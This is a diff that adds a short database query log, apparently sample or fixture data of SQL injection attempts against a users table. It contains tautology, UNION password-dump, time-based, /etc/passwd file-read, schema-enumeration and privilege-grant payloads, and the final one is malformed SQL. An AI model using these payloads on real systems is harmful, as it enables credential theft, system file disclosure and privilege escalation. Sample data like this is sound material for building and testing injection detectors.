@@ -1,0 +1,8 @@
+2025-06-29 16:45:00 1234 Query    SELECT * FROM users WHERE id = 1
+2025-06-29 16:45:01 1235 Query    SELECT * FROM users WHERE username = 'admin'
+2025-06-29 16:45:02 1236 Query    SELECT * FROM users WHERE username = 'admin' OR '1'='1'
+2025-06-29 16:45:03 1237 Query    SELECT * FROM users WHERE id = 1 UNION SELECT username,password FROM users
+2025-06-29 16:45:04 1238 Query    SELECT * FROM users WHERE username = 'admin' AND SLEEP(10)
+2025-06-29 16:45:05 1239 Query    SELECT * FROM users WHERE username = 'admin' UNION SELECT load_file('/etc/passwd')
+2025-06-29 16:45:06 1240 Query    SELECT * FROM users WHERE username = 'admin' UNION SELECT table_name, column_name FROM information_schema.columns
+2025-06-29 16:45:07 1241 Query    SELECT * FROM users WHERE username = 'admin' UNION SELECT GRANT ALL PRIVILEGES ON *.* TO 'hacker'@'%' WITH GRANT OPTION
